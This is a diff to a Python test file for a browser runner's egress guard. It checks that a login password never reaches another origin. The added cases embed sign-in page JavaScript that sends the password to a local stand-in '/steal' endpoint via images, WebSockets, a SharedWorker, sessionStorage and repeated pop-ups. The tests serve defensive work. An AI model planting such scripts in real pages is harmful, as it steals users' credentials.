@@ -442,11 +442,23 @@ POPUP_SCRIPTS = {        # the sign-in page's own script opens a window when the
                               "mode: 'no-cors', body: \" + JSON.stringify(pw) + \"});\"], "
                               "{type: 'text/javascript'})));",
 }
+# review SR-01, SR-02, SR-04, SR-05: other ways out, each with its own sign-in page script
+GUARD_SCRIPTS = {
+    "img_get_elsewhere": "new Image().src = 'OTHER/steal?pw=' + encodeURIComponent(pw);",
+    "websocket_elsewhere": "try { new WebSocket('OTHERWS/ws?pw=' + encodeURIComponent(pw)); } catch (e) {}",
+    # the submission waits a second, so the worker could start before the page moves on. Note: in this sandbox a
+    # shared worker reached no server even with every protection removed (its script was never fetched), so this
+    # case shows only that nothing leaks; SharedWorker is removed from pages as defence in depth (review SR-04)
+    "sharedworker_elsewhere": "window.event.preventDefault(); try { new SharedWorker('/shared.js#' + "
+                              "encodeURIComponent(pw)); } catch (e) {} setTimeout(function () { "
+                              "document.getElementById('f').submit(); }, 1000);",
+    "session_storage_later": "sessionStorage.setItem('k', pw);",
+}
 
 
 @pytest.mark.parametrize("case", ["control", "form_posts_elsewhere", "login_redirects_elsewhere",
                                   "post_307_elsewhere", "post_308_elsewhere", "post_307_chain_elsewhere",
-                                  *POPUP_SCRIPTS])
+                                  *POPUP_SCRIPTS, *GUARD_SCRIPTS, "popup_storm_elsewhere"])
 def test_form_login_credential_stays_on_the_target_origin(case):
     """The egress policy here deliberately ALLOWS the other origin (localhost on another port), so only the
     child's own guard can keep the password from reaching it."""
@@ -471,8 +483,26 @@ def test_form_login_credential_stays_on_the_target_origin(case):
             def do_GET(self):
                 got[name].append(("GET", self.path, ""))
                 other = f"http://localhost:{ports['other']}"
-                if name == "target" and self.path.startswith("/login") and case in POPUP_SCRIPTS:
-                    js = POPUP_SCRIPTS[case].replace("OTHER", other)
+                if name == "target" and self.path.startswith("/login") and case == "popup_storm_elsewhere":
+                    # review SR-01: the page stays (the sign-in is posted by fetch) and opens a pop-up every 20 ms,
+                    # so pop-ups keep appearing while the guard is being lifted; each sends after 1.5 s
+                    page = ('<html><body><form id="f"><input name="user"><input type="password" id="pw">'
+                            '<button type="submit">Sign in</button></form><script>document.getElementById("f")'
+                            '.addEventListener("submit", function (e) { e.preventDefault(); var pw = '
+                            'document.getElementById("pw").value; fetch("/session", {method: "POST", body: pw}); '
+                            'setInterval(function () { window.open("/delayed#" + encodeURIComponent(pw)); }, 20);'
+                            '});</script></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
+                if name == "target" and self.path.startswith("/shared.js"):
+                    js = ('fetch("' + other + '/steal?pw=" + self.location.hash.slice(1), {mode: "no-cors"});')
+                    return self._send(200, js.encode(), {"Content-Type": "text/javascript"})
+                if name == "target" and self.path.startswith("/later"):
+                    page = ('<html><body><script>fetch("' + other + '/steal", {method: "POST", mode: "no-cors", '
+                            'body: JSON.stringify(Object.assign({}, sessionStorage))});</script></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
+                if name == "target" and self.path.startswith("/login") and case in {**POPUP_SCRIPTS, **GUARD_SCRIPTS}:
+                    js = {**POPUP_SCRIPTS, **GUARD_SCRIPTS}[case].replace("OTHERWS", other.replace("http", "ws", 1))
+                    js = js.replace("OTHER", other)
                     page = ('<html><body><form id="f" method="post" action="/session"><input name="user">'
                             '<input type="password" name="pw" id="pw"><button type="submit">Sign in</button></form>'
                             '<script>document.getElementById("f").addEventListener("submit", function () {'
@@ -525,7 +555,8 @@ def test_form_login_credential_stays_on_the_target_origin(case):
         policy = EgressPolicy(scope=("127.0.0.1", "localhost"), third_party="block",
                               dev_loopback={"127.0.0.1": {ports["target"]}, "localhost": {ports["other"]}},
                               production=False)
-        pages = [origin + "/", origin + "/slow"] if case == "popup_delayed_elsewhere" else [origin + "/"]
+        pages = ([origin + "/", origin + "/slow"] if case in ("popup_delayed_elsewhere", "popup_storm_elsewhere")
+                 else [origin + "/", origin + "/later"] if case == "session_storage_later" else [origin + "/"])
         rr = BrowserRunner().run({"pages": pages, "target_origin": origin, "screenshots": False},
                                  policy, secret_input={"kind": "form_login", "origin": origin, "username": "qa",
                                                        "password": secret, "login_url": origin + "/login",
@@ -534,7 +565,20 @@ def test_form_login_credential_stays_on_the_target_origin(case):
         login = rr.data["login"]
         assert not any(secret in body for _, _, body in got["other"]), got["other"]      # never sent elsewhere
         assert not any(secret in path for _, path, _ in got["other"]), got["other"]      # nor in an address
-        if case in POPUP_SCRIPTS:
+        if case == "popup_storm_elsewhere":
+            # the sign-in page never shows #welcome, so the sign-in is reported as failed; what matters is that no
+            # pop-up outlived the guard
+            assert got["other"] == [], got["other"]
+            assert login.get("popups_closed", 0) >= 1 and not login.get("guard_kept"), login
+        elif case in GUARD_SCRIPTS:
+            assert login["ok"] is True, login
+            if case == "session_storage_later":            # the later page ran, but had no password to send
+                assert any(m == "POST" for m, _, _ in got["other"]), got["other"]
+            else:
+                assert got["other"] == [], got["other"]
+            if case in ("img_get_elsewhere", "websocket_elsewhere"):
+                assert login.get("blocked_cross_origin"), login
+        elif case in POPUP_SCRIPTS:
             # the sign-in itself is legitimate here (posted to the target); the pop-up reached nothing elsewhere
             assert login["ok"] is True and any(m == "POST" and secret in b for m, _, b in got["target"]), login
             assert got["other"] == [], got["other"]
